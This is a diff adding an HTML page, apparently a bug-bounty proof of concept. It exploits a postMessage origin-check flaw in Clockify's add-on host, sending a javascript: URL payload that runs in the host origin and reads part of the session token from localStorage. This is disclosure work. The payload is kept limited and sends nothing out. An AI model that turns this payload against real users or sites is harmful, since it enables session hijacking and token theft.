@@ -1,0 +1,53 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>PoC Add-on</title>
+<style>
+  body{font:14px/1.5 system-ui,sans-serif;margin:0;padding:16px;background:#fff;color:#111}
+  h1{font-size:15px;margin:0 0 10px}
+  button{font:inherit;padding:8px 14px;border:1px solid #c33;background:#fee;color:#900;border-radius:6px;cursor:pointer}
+  pre{background:#f4f4f5;padding:10px;border-radius:6px;white-space:pre-wrap;word-break:break-all;font-size:12px}
+  .muted{color:#666;font-size:12px}
+</style>
+</head>
+<body>
+<h1>Add-on sandbox-escape PoC</h1>
+<p class="muted">
+  This page is the add-on, loaded by the host in a cross-origin iframe from
+  <code>0xmrma.github.io</code>. It is NOT <code>app.clockify.me</code>.
+  The button posts one <code>navigate</code> / <code>redirect</code> window event to the host.
+</p>
+
+<button id="go">Send navigate/redirect to host</button>
+
+<p class="muted">Sent payload:</p>
+<pre id="sent"></pre>
+<p class="muted">What the host did (read back from the host document title):</p>
+<pre id="out">not run yet</pre>
+
+<script>
+// Proof payload. Runs in the HOST's origin if the host assigns it to its own location.href.
+// It only writes to the host's document.title and reads a 12-char prefix of the session token
+// so the video shows same-origin storage is readable. Nothing is transmitted anywhere.
+var PAYLOAD = "javascript:void(document.title='PWNED-ORIGIN:'+location.host"
+            + "+' tokenPrefix:'+String(localStorage.getItem('token')).slice(0,12))";
+
+var msg = JSON.stringify({
+  action: "navigate",
+  payload: { product: "CLOCKIFY", type: "redirect", param: PAYLOAD }
+});
+
+document.getElementById('sent').textContent = msg;
+
+document.getElementById('go').onclick = function(){
+  // the host's listener authenticates by event.source === addonIframe.contentWindow,
+  // never by event.origin, so this cross-origin frame is accepted.
+  parent.postMessage(msg, "*");
+  document.getElementById('out').textContent =
+    "message posted to parent. Check the host tab's title / run the verifier.";
+};
+</script>
+</body>
+</html>
